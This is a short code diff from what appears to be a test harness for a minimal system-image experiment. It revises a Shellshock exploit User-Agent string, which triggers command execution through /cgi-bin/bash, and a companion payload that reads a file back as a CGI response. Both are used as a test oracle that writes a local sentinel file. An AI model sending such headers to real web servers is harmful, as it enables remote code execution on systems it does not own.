@@ -57,7 +57,11 @@ P5_TCP_ON = b"tcp-on 8080"
 # serving proof the M1-F2 rule requires) and the exploit transaction rides
 # /cgi-bin/bash with its hostile User-Agent and an empty body; its graded
 # oracle is the HOST-side control-channel sentinel, never bash's reply.
-P5_EXPLOIT_UA = b"() { :;}; id>/scratch/rce-sentinel"
+# The trailing command runs under BASH, which has no busybox applet lookup —
+# the bare `id` of the P2 oracle shape is "command not found" there (runs
+# 50598311555/50602229195 diagnostics). The oracle re-enters via the staged
+# busybox sh, whose applet resolution serves /etc/sovereign-image.
+P5_EXPLOIT_UA = b"() { :;}; /bin/sh -c id>/scratch/rce-sentinel"
 P5_SH_PAYLOAD = (b'o=$(cat /etc/sovereign-image);'
                  b'printf "Content-Type: text/plain\\r\\n\\r\\n%s" "$o"')
 MARKER_LINE = b"sovereign minimal image experiment v1"
